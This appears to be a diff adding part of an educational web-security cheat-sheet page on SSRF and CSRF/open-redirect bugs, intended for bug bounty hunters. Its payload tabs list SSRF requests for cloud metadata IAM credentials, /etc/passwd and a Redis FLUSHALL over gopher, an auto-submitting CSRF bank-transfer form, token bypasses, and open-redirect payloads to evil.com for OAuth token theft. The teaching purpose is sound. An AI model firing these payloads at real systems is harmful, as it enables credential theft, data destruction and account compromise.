+            <button class="tab-btn" onclick="switchTab(this,'ssrf-tools')">🛠 Tools &amp; Tips</button>
+          </div>
+
+          <div class="tab-pane active" id="ssrf-explain">
+            <div class="explain-simple">
+              <strong>🟢 Simple Explanation</strong>
+              Imagine an office has a courier who delivers messages anywhere you tell them. You say: "Take this letter
+              to the factory's secret storage room." The courier accesses an internal area that outsiders can't reach.
+              SSRF is exactly this — the server makes internal/private requests on your behalf.
+            </div>
+            <div class="explain-tech">
+              <strong>🔵 Technical Explanation</strong>
+              In an SSRF vulnerability, the attacker forces the server to fetch arbitrary URLs — targeting internal
+              networks (192.168.x.x), localhost, or cloud metadata endpoints (169.254.169.254 — AWS IMDS). In cloud
+              environments, SSRF is extremely critical because IAM credentials can be leaked.
+            </div>
+            <div class="flow-wrap">
+              <div class="flow-step">Inject URL parameter</div>
+              <div class="flow-arrow">→</div>
+              <div class="flow-step">Server fetches the URL</div>
+              <div class="flow-arrow">→</div>
+              <div class="flow-step">Internal resource accessed</div>
+              <div class="flow-arrow">→</div>
+              <div class="flow-step highlight">Cloud Keys Stolen 🎯</div>
+            </div>
+            <div class="scenario-box">
+              <h4>☁️ Cloud SSRF Impact (AWS)</h4>
+              <p>On AWS, SSRF can hit the <strong>169.254.169.254</strong> metadata endpoint to leak IAM role
+                credentials — which can then be used to compromise the entire AWS account.</p>
+              <p>The Capital One breach (2019) happened exactly this way — SSRF → AWS IMDS → S3 data dump of 100M+
+                customer records.</p>
+            </div>
+          </div>
+
+          <div class="tab-pane" id="ssrf-payloads">
+            <div class="section-label">SSRF Payloads</div>
+            <div class="code-block">
+              <span class="code-label">SSRF PAYLOADS</span>
+              <span class="c-comment">// Basic internal access</span>
+              ?<span class="c-param">url</span>=http://127.0.0.1/
+              ?<span class="c-param">url</span>=http://localhost/admin
+              ?<span class="c-param">url</span>=http://192.168.1.1/
+
+              <span class="c-comment">// Cloud Metadata (AWS)</span>
+              ?<span class="c-param">url</span>=http://169.254.169.254/latest/meta-data/
+              ?<span class="c-param">url</span>=http://169.254.169.254/latest/meta-data/iam/security-credentials/
+
+              <span class="c-comment">// GCP Metadata</span>
+              ?<span class="c-param">url</span>=http://metadata.google.internal/computeMetadata/v1/
+
+              <span class="c-comment">// Azure Metadata</span>
+              ?<span class="c-param">url</span>=http://169.254.169.254/metadata/instance?api-version=2021-02-01
+
+              <span class="c-comment">// Bypass filters</span>
+              ?<span class="c-param">url</span>=http://2130706433/ <span class="c-comment">(127.0.0.1 in decimal)</span>
+              ?<span class="c-param">url</span>=http://0x7f000001/ <span class="c-comment">(127.0.0.1 in hex)</span>
+              ?<span class="c-param">url</span>=http://127.0.0.1.nip.io/
+              ?<span class="c-param">url</span>=http://[::1]/ <span class="c-comment">(IPv6)</span>
+
+              <span class="c-comment">// Protocol abuse</span>
+              ?<span class="c-param">url</span>=file:///etc/passwd
+              ?<span class="c-param">url</span>=dict://internal-host:11211/
+              ?<span class="c-param">url</span>=gopher://localhost:6379/_FLUSHALL
+            </div>
+          </div>
+
+          <div class="tab-pane" id="ssrf-tools">
+            <div class="section-label">Tools</div>
+            <div class="tools-grid">
+              <span class="tool-badge proxy"><span></span>Burp Collaborator</span>
+              <span class="tool-badge web"><span></span>SSRFmap</span>
+              <span class="tool-badge auto"><span></span>Gopherus</span>
+              <span class="tool-badge scan"><span></span>interactsh</span>
+              <span class="tool-badge ext"><span></span>ffuf</span>
+            </div>
+            <div class="section-label">Pro Tips</div>
+            <div class="tips-grid">
+              <div class="tip-box tip-red"><span class="tip-icon">☁️</span>
+                <div><strong>Cloud Bounty Gold</strong>AWS SSRF → <code>169.254.169.254</code> → IAM creds → S3/RDS/EC2
+                  access. This consistently yields critical findings.</div>
+              </div>
+              <div class="tip-box tip-blue"><span class="tip-icon">🔵</span>
+                <div><strong>Blind SSRF</strong>Use a Burp Collaborator URL — you'll get a notification when the server
+                  makes the request.</div>
+              </div>
+              <div class="tip-box tip-green"><span class="tip-icon">🔍</span>
+                <div><strong>Where to Hunt</strong>Webhook URLs, image fetchers, PDF generators, and "import from URL"
+                  features are all SSRF hotspots.</div>
+              </div>
+              <div class="tip-box tip-orange"><span class="tip-icon">⚡</span>
+                <div><strong>Gopher for Redis</strong>Use the Gopherus tool to exploit Redis/Memcached via the gopher://
+                  protocol through SSRF.</div>
+              </div>
+            </div>
+          </div>
+        </div>
+      </article>
+
+      <!-- ══ CARD 7: CSRF / Open Redirect ══ -->
+      <article class="vuln-card" id="csrf">
+        <div class="card-header">
+          <div class="card-num">07</div>
+          <div class="card-title-block">
+            <div class="card-title">CSRF &amp; Open Redirects</div>
+            <div class="card-subtitle">Cross-Site Request Forgery · URL Redirect Abuse</div>
+          </div>
+          <span class="severity-badge sev-high">⚠ HIGH</span>
+        </div>
+        <div class="card-body">
+          <div class="tabs">
+            <button class="tab-btn active" onclick="switchTab(this,'csrf-explain')">📖 Explain</button>
+            <button class="tab-btn" onclick="switchTab(this,'csrf-payloads')">💉 Payloads</button>
+            <button class="tab-btn" onclick="switchTab(this,'csrf-tools')">🛠 Tools &amp; Tips</button>
+          </div>
+
+          <div class="tab-pane active" id="csrf-explain">
+            <div class="explain-simple">
+              <strong>🟢 CSRF — Simple Explanation</strong>
+              Your bank account is open in the browser. Someone sends you a link. You click it — and without knowing,
+              you've just transferred your money! The website thinks you did it yourself. That's CSRF — unauthorized
+              actions using the victim's existing session.
+            </div>
+            <div class="explain-tech">
+              <strong>🔵 CSRF — Technical</strong>
+              In CSRF, the attacker creates a malicious page that sends a forged HTTP request to the target website from
+              the victim's browser. Since the browser automatically attaches cookies, the server assumes it's a
+              legitimate request. Missing or predictable CSRF tokens = vulnerable.
+            </div>
+            <div class="explain-simple" style="margin-top:14px;">
+              <strong>🟢 Open Redirect — Simple</strong>
+              A website says: "Where do you want to go? Tell me, I'll redirect you." You say "evil.com" — and it sends
+              you there! This is used in phishing attacks — redirect from a trusted domain to a malicious site.
+            </div>
+            <div class="flow-wrap">
+              <div class="flow-step">Victim is logged in</div>
+              <div class="flow-arrow">→</div>
+              <div class="flow-step">Clicks malicious link</div>
+              <div class="flow-arrow">→</div>
+              <div class="flow-step">Browser auto-sends cookies</div>
+              <div class="flow-arrow">→</div>
+              <div class="flow-step highlight">Action performed! 🎯</div>
+            </div>
+          </div>
+
+          <div class="tab-pane" id="csrf-payloads">
+            <div class="section-label">CSRF PoC HTML</div>
+            <div class="code-block">
+              <span class="code-label">CSRF POC</span>
+              <span class="c-comment">&lt;!-- Auto-submit form on page load --&gt;</span>
+              <span class="c-tag">&lt;html&gt;</span>
+              <span class="c-tag">&lt;body</span> <span class="c-attr">onload</span>=<span
+                class="c-value">"document.forms[0].submit()"</span><span class="c-tag">&gt;</span>
+              <span class="c-tag">&lt;form</span> <span class="c-attr">action</span>=<span
+                class="c-value">"https://bank.com/transfer"</span>
+              <span class="c-attr">method</span>=<span class="c-value">"POST"</span><span class="c-tag">&gt;</span>
+              <span class="c-tag">&lt;input</span> <span class="c-attr">type</span>=<span
+                class="c-value">"hidden"</span> <span class="c-attr">name</span>=<span class="c-value">"to"</span> <span
+                class="c-attr">value</span>=<span class="c-value">"attacker_account"</span><span
+                class="c-tag">/&gt;</span>
+              <span class="c-tag">&lt;input</span> <span class="c-attr">type</span>=<span
+                class="c-value">"hidden"</span> <span class="c-attr">name</span>=<span class="c-value">"amount"</span>
+              <span class="c-attr">value</span>=<span class="c-value">"10000"</span><span class="c-tag">/&gt;</span>
+              <span class="c-tag">&lt;/form&gt;</span>
+              <span class="c-tag">&lt;/body&gt;</span>
+              <span class="c-tag">&lt;/html&gt;</span>
+            </div>
+            <div class="section-label">CSRF Token Bypass Techniques</div>
+            <div class="code-block">
+              <span class="code-label">CSRF BYPASS</span>
+              <span class="c-comment">// 1. Remove the token completely</span>
+              POST /transfer HTTP/1.1
+              <span class="c-comment">(Remove csrf_token parameter completely)</span>
+
+              <span class="c-comment">// 2. Set token value to blank</span>
+              csrf_token=
+
+              <span class="c-comment">// 3. Use another user's valid token</span>
+              csrf_token=<span class="c-alert">other_users_valid_token</span>
+
+              <span class="c-comment">// 4. Try GET method (if server accepts it)</span>
+              GET /transfer?to=attacker&amount=1000
+            </div>
+            <div class="section-label">Open Redirect Payloads</div>
+            <div class="code-block">
+              <span class="code-label">OPEN REDIRECT</span>
+              <span class="c-comment">// Basic</span>
+              ?<span class="c-param">next</span>=https://evil.com
+              ?<span class="c-param">redirect</span>=//evil.com
+              ?<span class="c-param">url</span>=https://evil.com
+
+              <span class="c-comment">// Protocol bypass</span>
+              ?<span class="c-param">next</span>=//attacker.com
+              ?<span class="c-param">next</span>=////attacker.com
+              ?<span class="c-param">next</span>=https:attacker.com
+
+              <span class="c-comment">// Filter bypass</span>
+              ?<span class="c-param">next</span>=https://trusted.com@evil.com
+              ?<span class="c-param">next</span>=https://trusted.com.evil.com
+
+              <span class="c-comment">// OAuth abuse (Open Redirect → Token Theft)</span>
+              https://auth.target.com/oauth?redirect_uri=https://evil.com
+            </div>
+          </div>
+
+          <div class="tab-pane" id="csrf-tools">
+            <div class="section-label">Tools</div>
+            <div class="tools-grid">
+              <span class="tool-badge proxy"><span></span>Burp Suite</span>
+              <span class="tool-badge auto"><span></span>CSRF PoC Generator</span>
+              <span class="tool-badge web"><span></span>XSRFProbe</span>
+              <span class="tool-badge scan"><span></span>OWASP ZAP</span>
+            </div>
+            <div class="section-label">Pro Tips</div>
+            <div class="tips-grid">
+              <div class="tip-box tip-green"><span class="tip-icon">🟢</span>
+                <div><strong>Burp PoC</strong>Burp → Right click on request → Engagement Tools → Generate CSRF PoC.
+                  Fastest way to test!</div>
+              </div>
+              <div class="tip-box tip-orange"><span class="tip-icon">🔗</span>
+                <div><strong>Open Redirect → OAuth</strong>Find an open redirect in the OAuth redirect_uri and you can
+                  steal the access token. Critical finding!</div>
+              </div>
+              <div class="tip-box tip-blue"><span class="tip-icon">🔵</span>
+                <div><strong>SameSite Cookie</strong>SameSite=Strict cookie? CSRF is nearly impossible. SameSite=Lax?
+                  GET-based attacks still work.</div>
+              </div>
+              <div class="tip-box tip-purple"><span class="tip-icon">⚡</span>
+                <div><strong>CORS + CSRF Chain</strong>Misconfigured CORS combined with CSRF lets you read sensitive
+                  data using XHR/fetch.</div>
+              </div>
+            </div>
+          </div>
+        </div>
+      </article>
+
+    </main>
+  </div>
+
+  <!-- ═══════════════ FOOTER ═══════════════ -->
+  <footer class="site-footer">
+    <div class="footer-inner">
+      <div style="display:flex; align-items:center; justify-content:center; gap:12px; margin-bottom:8px;">
+        <svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" width="116" height="47" viewBox="0 0 116 47" fill="none"><rect width="116" height="47" fill="url(#pattern0_640_1276)"/>
+<defs>
+<pattern id="pattern0_640_1276" patternContentUnits="objectBoundingBox" width="1" height="1">
+<use xlink:href="#image0_640_1276" transform="matrix(0.002 0 0 0.00493617 0 -0.0380426)"/>
+</pattern>
+<image id="image0_640_1276" width="500" height="218" xlink:href="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAfQAAADaCAYAAABQB7B4AAAgAElEQVR4AeydB1hTV//H6b/v2/Z927dv3/0K1NHa2lo7tO6NA/fWuvdEJAMICI43Kiom7L33jIQVEhIIRFZYIWEYBIKi4rZqm9aooNz/cwI3hnADOFk/nuc8595zc8895/P7cb/3nHvOuQYG8AcEgAAQAAJAAAgAASAABIAAEAACQAAIAAEgAASAABAAAkAACAABIAAEgAAQAAJAAAgAASAABIAAEAACQAAIAAEgAASAABAAAkAACAABIAAEgAAQAAJAAAgAASAABIAAEAACQAAIAAEgAASAABAAAkAACAABIAAEgAAQAAJAAAgAASAABIAAEAACQAAIAAEgAASAABAAAkAACAABIAAEgAAQAAJAAAgAASAABIAAEAACQAAIAAEgAASAABAAAkAACAABIAAEgAAQAAJAAAgAASAABIAAEAACQAAIAAEgAASAABAAAkAACAABIAAEgAAQAAJAAAgAASAABIAAEAACQAAIAAEgAASAABAAAkAACAABIAAEgAAQAAJAAAgAASAABIAAEAACQAAIAAEgAASAABAAAkAACAABIAAEgAAQAAJAAAgAASAABIAAEAACQAAIAAEgAASAABAAAkAACAABIAAEgAAQAAJAAAgAASAABIAAEAACQAAIAAEgAASAABAAAkAACAABIAAEgAAQAAJAAAgAASAABIAAEAACQAAIAAEgAASAABAAAkAACAABIAAEgAAQAAJAAAgAASAABIAAEAACQAAIAAEgAASAABAAAkAACAABIAAEgAAQAAJAAAgAASAABIAAEAACQAAIAAEgAASAABAAAkAACAABIAAEgAAQAAJAAAgAASAABIAAEAACQOCNEbhb89DwnuKesTpcu2eMSbA/vrGLQcYDigCGYe/83KgyQr71c63KCJNj7w0oAFBZIAAEgMDbIlCd3LhQdPS8MPeYPC//ZHWe2Lkmt9C1LqzUu96mMvKypSL9FlUhuL7kUvb1Ebcrf/lMqcT+8bbKBtfp/QSwW9iHv9x6NOxK6e3P6vl3hp9nXzOpTrxGLQ+9aFniWW9d4Fznk3/mQk6uQ3VeDl1+LvfEeapEIoEHxt5vWighEAACfY1AveA6LcOy4mGGVQXWGsqxDKvypwKrchVKz7SufJhhU3E3y66yUkQ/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